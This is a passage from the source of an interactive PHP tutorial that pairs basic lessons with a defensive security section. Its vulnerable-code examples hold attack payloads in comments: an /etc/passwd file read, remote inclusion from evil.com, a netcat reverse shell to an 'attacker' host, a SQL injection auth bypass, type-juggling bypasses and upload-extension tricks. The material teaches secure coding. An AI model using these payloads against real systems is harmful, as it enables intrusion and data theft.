+ +`<div class="note"><b>Handy:</b> <code>strlen</code>, <code>strtoupper/strtolower</code>, <code>ucfirst</code>, <code>trim</code>, <code>str_replace</code>, <code>substr</code>, <code>str_repeat</code>, <code>explode</code>/<code>implode</code>, <code>sprintf</code>.</div>`,
+ exercise:{prompt:`Using interpolation, echo <code>2 x 3 = 6</code> by computing the product inside the string (hint: compute it outside, or concatenate).`,starter:`$p = 2 * 3;\necho `,solution:`$p = 2 * 3; echo "2 x 3 = $p";`,hint:`Store <code>2 * 3</code> in a variable, then interpolate it.`}},
+
+{id:'arrays',part:'Part 2 — Arrays',module:'Collections',title:'Indexed arrays',
+ body:`<p>Ordered lists, zero-indexed, created with <code>[]</code>.</p>`
+ +codeblock(`$ips = ["10.0.0.1", "10.0.0.2", "10.0.0.3"];\necho $ips[0];\necho "\\n";\necho count($ips);\narray_push($ips, "10.0.0.4");\necho "\\n" . implode(", ", $ips);`)
+ ,
+ exercise:{prompt:`Create <code>[10, 20, 30]</code> and echo the sum using <code>array_sum</code>.`,starter:`$a = [10, 20, 30];\necho `,solution:`$a = [10, 20, 30]; echo array_sum($a);`,hint:`<code>array_sum($a)</code> → 60`}},
+
+{id:'assoc',part:'Part 2 — Arrays',module:'Collections',title:'Associative arrays',
+ body:`<p>Key–value maps — PHP's most-used structure, with <code>=&gt;</code>.</p>`
+ +codeblock(`$user = [\n  "name" => "Ilyas",\n  "role" => "security engineer",\n  "level" => 5\n];\necho $user["name"] . " — " . $user["role"];`)
+ +codeblock(`$user = ["a" => 1, "b" => 2];\nforeach ($user as $key => $value) {\n  echo "$key = $value\\n";\n}`)
+ ,
+ exercise:{prompt:`Make an array <code>["name" => "Sara", "age" => 30]</code> and echo the name.`,starter:`$u = `,solution:`$u = ["name" => "Sara", "age" => 30]; echo $u["name"];`,hint:`Access with <code>$u["name"]</code>.`}},
+
+{id:'arrayfn',part:'Part 2 — Arrays',module:'Collections',title:'Array functions',
+ body:`<p>Common tools: <code>count</code>, <code>in_array</code>, <code>array_keys</code>, <code>array_values</code>, <code>sort</code>, <code>implode</code>/<code>explode</code>, <code>array_sum</code>, <code>range</code>.</p>`
+ +codeblock(`$nums = [3, 1, 2];\nsort($nums);\necho implode(",", $nums);\necho "\\n";\necho in_array(2, $nums) ? "has 2" : "no";\necho "\\n";\n$parts = explode("-", "a-b-c");\necho $parts[2];`)
+ ,
+ exercise:{prompt:`Split <code>"x,y,z"</code> on commas with <code>explode</code> and echo the middle element.`,starter:`$p = explode(",", "x,y,z");\necho `,solution:`$p = explode(",", "x,y,z"); echo $p[1];`,hint:`<code>explode(",", "x,y,z")</code> then index <code>[1]</code>.`}},
+
+{id:'conditionals',part:'Part 3 — Logic & functions',module:'Control flow',title:'Conditionals',
+ body:`<p><code>if / elseif / else</code>, plus the ternary and null-coalescing shortcuts.</p>`
+ +codeblock(`$score = 72;\nif ($score >= 90) {\n  echo "A";\n} elseif ($score >= 60) {\n  echo "Pass";\n} else {\n  echo "Fail";\n}`)
+ +codeblock(`$user = null;\necho $user ?? "guest";`)
+ ,
+ exercise:{prompt:`If <code>$x</code> (set to 150) is greater than 100, echo <code>big</code>, else <code>small</code> — use a ternary.`,starter:`$x = 150;\necho `,solution:`$x = 150; echo $x > 100 ? "big" : "small";`,hint:`<code>$x > 100 ? "big" : "small"</code>`}},
+
+{id:'loops',part:'Part 3 — Logic & functions',module:'Control flow',title:'Loops',
+ body:`<p><code>for</code>, <code>while</code>, and the array-friendly <code>foreach</code>.</p>`
+ +codeblock(`for ($i = 1; $i <= 3; $i++) {\n  echo "round $i\\n";\n}`)
+ +codeblock(`$ports = [22, 80, 443];\nforeach ($ports as $p) {\n  echo "scanning port $p\\n";\n}`)
+ ,
+ exercise:{prompt:`Sum the numbers 1 through 5 with a <code>for</code> loop and echo the total (15).`,starter:`$total = 0;\n`,solution:`$total = 0; for ($i = 1; $i <= 5; $i++) { $total += $i; } echo $total;`,hint:`Add <code>$i</code> to <code>$total</code> each iteration.`}},
+
+{id:'functions',part:'Part 3 — Logic & functions',module:'Functions',title:'Functions',
+ body:`<p>Reusable logic with <code>function</code>. Parameters can have defaults.</p>`
+ +codeblock(`function square($n) {\n  return $n * $n;\n}\necho square(6);`)
+ +codeblock(`function greet($name, $greeting = "Hi") {\n  return "$greeting, $name";\n}\necho greet("Sara") . "\\n";\necho greet("Sara", "Welcome");`)
+ ,
+ exercise:{prompt:`Write <code>double($n)</code> returning <code>$n * 2</code>, and echo <code>double(21)</code>.`,starter:`function double($n) {\n  \n}\n`,solution:`function double($n) { return $n * 2; } echo double(21);`,hint:`<code>return $n * 2;</code> then <code>echo double(21);</code>`}},
+
+{id:'sec-sqli',part:'Part 4 — PHP Security',module:'Injection',title:'SQL injection & prepared statements',
+ body:`<p>The classic server-side bug: building SQL by concatenating user input. As a pentester you exploit it; as a developer you kill it with <b>prepared statements</b>.</p>
+ <h3>Vulnerable</h3>`
+ +staticblock(`// VULNERABLE — $name goes straight into the SQL\n$name = $_GET['name'];           // e.g.  ' OR '1'='1\n$sql = "SELECT * FROM users WHERE name = '$name'";\n$result = $db->query($sql);      // auth bypass / data dump`,'php','illustrative · needs a database')
+ +`<h3>Safe — prepared statement</h3>`
+ +staticblock(`// SAFE — the query structure is fixed; data is bound separately\n$stmt = $pdo->prepare("SELECT * FROM users WHERE name = ?");\n$stmt->execute([$name]);         // $name can never change the SQL\n$rows = $stmt->fetchAll();`,'php','illustrative · PDO')
+ +`<div class="note bad"><b>Rule:</b> never interpolate user input into SQL. Use <b>PDO</b> or <b>mysqli</b> prepared statements with bound parameters — the single most important PHP security habit.</div>`},
+
+{id:'sec-xss',part:'Part 4 — PHP Security',module:'Output',title:'XSS & output encoding',
+ body:`<p>When PHP echoes user input into a page without encoding, injected markup runs in the victim's browser (Cross-Site Scripting). The fix is <code>htmlspecialchars()</code> — and you can run it right here.</p>`
+ +codeblock(`$comment = "<script>alert('xss')<\/script>";\n// VULNERABLE: echo $comment;  (the script would run)\n// SAFE:\necho htmlspecialchars($comment);`)
+ +`<div class="note bad"><b>Rule:</b> encode on output with <code>htmlspecialchars($s, ENT_QUOTES, 'UTF-8')</code>. <code>ENT_QUOTES</code> also encodes single quotes (needed inside attributes). Pair it with a Content-Security-Policy.</div>`,
+ exercise:{prompt:`Use <code>htmlspecialchars</code> to safely encode the string <code>&lt;b&gt;hi&lt;/b&gt;</code> and echo the result.`,starter:`echo htmlspecialchars(`,solution:`echo htmlspecialchars("<b>hi</b>");`,hint:`<code>htmlspecialchars("&lt;b&gt;hi&lt;/b&gt;")</code>`}},
+
+{id:'sec-validate',part:'Part 4 — PHP Security',module:'Input',title:'Input validation',
+ body:`<p>Never trust input. <code>filter_var()</code> validates common formats; combine with allowlists and strict types.</p>`
+ +codeblock(`$email = "ilyas@uemf.ma";\nif (filter_var($email, FILTER_VALIDATE_EMAIL)) {\n  echo "valid email";\n} else {\n  echo "rejected";\n}`)
+ +codeblock(`$age = filter_var("25", FILTER_VALIDATE_INT);\necho $age === false ? "not an int" : "age is $age";`)
+ +`<div class="note"><b>Rule:</b> validate on the server (the client is bypassable), use <code>filter_var</code> / strict comparisons, and allowlist acceptable values rather than blocklisting bad ones.</div>`,
+ exercise:{prompt:`Validate the email <code>a@b.com</code> with <code>filter_var</code> and <code>FILTER_VALIDATE_EMAIL</code>; echo <code>valid</code> if it passes.`,starter:`if (filter_var("a@b.com", FILTER_VALIDATE_EMAIL)) {\n  \n}`,solution:`if (filter_var("a@b.com", FILTER_VALIDATE_EMAIL)) { echo "valid"; }`,hint:`Echo <code>"valid"</code> inside the <code>if</code>.`}},
+
+{id:'sec-pw',part:'Part 4 — PHP Security',module:'Auth',title:'Password hashing & more',
+ body:`<p>Store passwords with <code>password_hash()</code> (bcrypt/argon2, salted) and check with <code>password_verify()</code> — never <code>md5</code>/<code>sha1</code>.</p>`
+ +codeblock(`$hash = password_hash("secret", PASSWORD_DEFAULT);\necho "stored hash:\\n" . $hash;`)
+ +staticblock(`// Later, at login:\nif (password_verify($input, $hash)) {\n  echo "login ok";    // timing-safe comparison\n}`,'php','illustrative · password_verify')
+ +`<h3>Other must-knows</h3>
+ <ul>
+ <li><b>File inclusion:</b> never <code>include($_GET['page'])</code> — LFI/RFI. Allowlist pages.</li>
+ <li><b>Uploads:</b> don't trust the filename or MIME; store with a generated name outside the web root.</li>
+ <li><b>extract($_POST)</b> / <b>register_globals</b>: let user keys overwrite your variables — avoid.</li>
+ <li><b>Hash comparison:</b> use <code>hash_equals()</code>, never <code>==</code> (PHP 'magic hash' type-juggling: <code>'0e1' == '0e2'</code>).</li>
+ </ul>`},
+
+{id:'juggle',part:'Part 1 — Foundations',module:'Comparison',title:'== vs === (type juggling)',
+ body:`<p>PHP has two equality operators, and the difference is a security story. <code>==</code> is <b>loose</b> — it converts types before comparing. <code>===</code> is <b>strict</b> — same value <i>and</i> same type.</p>`
+ +codeblock(`var_dump(0 == "0");     // true  — "0" converted to 0\nvar_dump(0 === "0");    // false — different types\necho (0 == "0") ? "loose-equal\\n" : "";\necho (0 === "0") ? "" : "strict-differs\\n";`)
+ +`<div class="note bad"><b>Loose comparison is a real vulnerability source.</b> Historically <code>0 == "admin"</code> evaluated true (a string with no leading digits became 0), letting attackers bypass checks. Magic hashes like <code>"0e123..." == "0e456..."</code> both parse as <code>0</code> in scientific notation and compare equal. <b>Always use <code>===</code></b> for security-sensitive comparisons (tokens, passwords, auth).</div>`,
+ exercise:{prompt:`Show the difference: print <code>same</code> if <code>5 === 5</code> (strict) and <code>diff</code> if <code>5 === "5"</code> is false. Use two echos.`,starter:`echo (5 === 5) ? "same" : "";\n`,solution:`echo (5 === 5) ? "same" : "";\necho (5 === "5") ? "" : "diff";`,hint:`<code>5 === "5"</code> is false (int vs string).`}},
+
+{id:'superglobals',part:'Part 1 — Foundations',module:'Web input',title:'Superglobals & request data',
+ body:`<p>PHP's reason for existing is handling web requests. <b>Superglobals</b> expose request data: <code>$_GET</code> (query string), <code>$_POST</code> (form body), <code>$_COOKIE</code>, <code>$_SESSION</code>, <code>$_FILES</code>, <code>$_SERVER</code>. <i>(Illustrative — no live request here.)</i></p>`
+ +staticblock(`// URL:  /profile.php?id=42&name=Ilyas\n$id   = $_GET['id'];      // "42"  (always a STRING from the request)\n$name = $_GET['name'];    // "Ilyas"\n\n$user = $_POST['username'];   // from a submitted form\n$token = $_COOKIE['session'];  // from the client's cookie`,'php','illustrative')
+ +`<div class="note bad"><b>Every superglobal is attacker-controlled input.</b> The entire PHP security section below is about what happens when this request data reaches a dangerous sink — a query, the filesystem, a shell, <code>eval</code>, or <code>unserialize</code>. Treat <code>$_GET</code>/<code>$_POST</code>/<code>$_COOKIE</code> as hostile until validated.</div>`},
+
+{id:'sec-lfi',part:'Part 4 — PHP Security',module:'File inclusion',title:'⚠ File inclusion (LFI/RFI)',
+ body:`<p>PHP can execute code from a filename at runtime via <code>include</code>/<code>require</code>. Let user input choose that file and you get <b>Local/Remote File Inclusion</b> — a classic PHP-specific RCE path.</p>`
+ +staticblock(`// VULNERABLE\n$page = $_GET['page'];\ninclude("pages/" . $page . ".php");\n\n// ?page=../../../../etc/passwd%00   -> read arbitrary files (LFI)\n// ?page=http://evil.com/shell       -> run remote code (RFI, if allow_url_include)\n// ?page=php://filter/convert.base64-encode/resource=config  -> leak source`,'php','illustrative')
+ +`<div class="note bad"><b>Defenses:</b> never build an <code>include</code> path from input. Use an <b>allow-list</b> (<code>$pages = ['home'=>'home.php', ...]; include $pages[$key];</code>), disable <code>allow_url_include</code>/<code>allow_url_fopen</code>, and canonicalize + confirm the resolved path stays inside the intended directory.</div>`},
+
+{id:'sec-cmdi',part:'Part 4 — PHP Security',module:'Command injection',title:'⚠ Command injection',
+ body:`<p>PHP's <code>system</code>, <code>exec</code>, <code>shell_exec</code>, <code>passthru</code> and backticks run OS commands. User input in the command string lets an attacker chain their own.</p>`
+ +staticblock(`// VULNERABLE\n$host = $_GET['host'];\nsystem("ping -c 1 " . $host);\n// ?host=8.8.8.8; cat /etc/passwd   -> runs cat after ping\n// ?host=8.8.8.8 | nc attacker 4444 -e /bin/sh  -> reverse shell\n\n// SAFER: validate strictly + escape\nif (!filter_var($host, FILTER_VALIDATE_IP)) die("bad host");\nsystem("ping -c 1 " . escapeshellarg($host));`,'php','illustrative')
+ +`<div class="note bad"><b>Rule:</b> avoid shelling out from a web app. If you must, allow-list/validate the input, use <code>escapeshellarg()</code> on every argument, and never pass raw request data to a shell. Prefer native PHP functions over spawning processes.</div>`},
+
+{id:'sec-upload',part:'Part 4 — PHP Security',module:'File uploads',title:'⚠ Unrestricted file upload',
+ body:`<p>If an app lets users upload files and stores them in a web-reachable directory without checking the type, an attacker uploads <code>shell.php</code> and browses to it — instant RCE.</p>`
+ +staticblock(`// VULNERABLE\nmove_uploaded_file($_FILES['f']['tmp_name'], "uploads/" . $_FILES['f']['name']);\n// upload shell.php, then visit /uploads/shell.php  -> code execution\n// Bypasses seen in the wild: shell.php.jpg, shell.pHp, trailing dot/space,\n// double extension, content-type spoofing.`,'php','illustrative')
+ +`<div class="note bad"><b>Defenses:</b> validate the real content type (not the client-supplied one), allow-list extensions, <b>rename</b> uploads to a random name with a safe extension, store them <b>outside the web root</b> (serve via a script), and turn off PHP execution in the upload directory (<code>php_admin_flag engine off</code>). Never trust <code>$_FILES['f']['name']</code> or its MIME.</div>`},
+
+{id:'sec-juggle-auth',part:'Part 4 — PHP Security',module:'Type juggling',title:'⚠ Type-juggling auth bypass',
+ body:`<p>The <code>==</code> you met in foundations becomes an exploit when it guards authentication. Loose comparison and functions that mishandle arrays let attackers slip past checks.</p>`
+ +staticblock(`// VULNERABLE: loose compare of a secret token\nif ($_GET['token'] == $secret) { grantAccess(); }\n// If $secret is "0e831..." (a magic hash), token=0e0 compares equal.\n\n// VULNERABLE: strcmp returns NULL (-> loosely == 0) when given an array\nif (strcmp($_POST['pw'], $real) == 0) { login(); }\n// Send pw[]=x  -> strcmp(array,string) is NULL, NULL == 0 is true -> bypass`,'php','illustrative')
+ +`<div class="note bad"><b>Defenses:</b> compare with <code>===</code>, and for secrets/MACs use <code>hash_equals()</code> (constant-time, type-safe). Validate that inputs are the expected type before comparing — reject arrays where a string is expected.</div>`},
+
+{id:'sec-unserialize',part:'Part 4 — PHP Security',module:'Object injection',title:'⚠ unserialize() object injection',
+ body:`<p>Like Java, PHP can rebuild objects from a string with <code>unserialize()</code>. On untrusted input, an attacker crafts an object whose <b>magic methods</b> (<code>__wakeup</code>, <code>__destruct</code>) fire a <b>POP gadget chain</b> — reaching code execution or file writes.</p>`
+ +staticblock(`// VULNERABLE\n$data = unserialize($_COOKIE['prefs']);\n// Attacker supplies a crafted serialized object; its __destruct()\n// (e.g. a cache class that writes a file) runs with attacker-chosen\n// properties -> webshell written, or RCE via a gadget chain.`,'php','illustrative')
+ +`<div class="note bad"><b>Defenses:</b> never <code>unserialize()</code> untrusted data. Use <code>json_decode()</code> for data interchange (it doesn't instantiate objects). If you must, pass <code>['allowed_classes' => false]</code> and keep gadget-prone libraries patched. Same principle as Java deserialization.</div>`},
+{id:'cheatsheet',ref:true,part:'Reference',module:'Reference',title:'📘 Cheat sheet',
+ body:`<p>One-screen reference. Open the Runner and try any of these.</p>
+ <h2>Basics</h2>
+ <table class="tbl"><tr><th>Syntax</th><th>Meaning</th></tr>
+ <tr><td><code>$x = 5;</code></td><td>variable (always <code>$</code>)</td></tr>
+ <tr><td><code>echo $a . $b;</code></td><td>output + string concat</td></tr>
+ <tr><td><code>"Hi $name"</code></td><td>interpolation (double quotes)</td></tr>
+ <tr><td><code>function f($a, $b=1){}</code></td><td>function + default</td></tr></table>
+ <h2>Arrays</h2>
+ <table class="tbl"><tr><th>Form</th><th>Meaning</th></tr>
+ <tr><td><code>[1, 2, 3]</code></td><td>indexed</td></tr>
+ <tr><td><code>["k" => "v"]</code></td><td>associative</td></tr>
+ <tr><td><code>foreach($a as $k => $v)</code></td><td>iterate</td></tr>
+ <tr><td><code>count / in_array / implode</code></td><td>length / contains / join</td></tr></table>
+ <h2>Comparison</h2>
+ <table class="tbl"><tr><th>Op</th><th>Meaning</th></tr>
+ <tr><td><code>==</code> / <code>===</code></td><td>loose / strict (type too)</td></tr>
+ <tr><td><code>??</code></td><td>null-coalescing</td></tr>
+ <tr><td><code>?:</code></td><td>ternary</td></tr></table>
+ <h2>Security quick rules</h2>
+ <table class="tbl"><tr><th>Do</th><th>Not</th></tr>
+ <tr><td>PDO prepared statements</td><td>interpolate input into SQL</td></tr>
+ <tr><td><code>htmlspecialchars(.. ENT_QUOTES)</code></td><td>echo user input raw</td></tr>
+ <tr><td><code>filter_var</code> + allowlists</td><td>trust client input</td></tr>
+ <tr><td><code>password_hash</code> / <code>password_verify</code></td><td>md5 / sha1 passwords</td></tr>
+ <tr><td><code>hash_equals</code> / <code>===</code></td><td><code>==</code> on hashes/tokens</td></tr>
+ <tr><td>allowlist includes</td><td><code>include($_GET[...])</code></td></tr></table>`},
+
+{id:'quiz',part:'Reference',module:'Assessment',title:'🎯 Quiz',
+ body:`<p>Shuffled questions across PHP foundations and security, Easy → Impossible. Each must be answered correctly to advance; your <b>first-try</b> score is tracked.</p><div id="quizbox"></div>`,
+ onRender:function(){buildQuizSeq();renderQuizStep();}}
+];
+
+/* ---------- boot ---------- */
+loadDone();renderSide();renderQuick();updateProgress();go(0);
+</script>
+</body>
+</html>
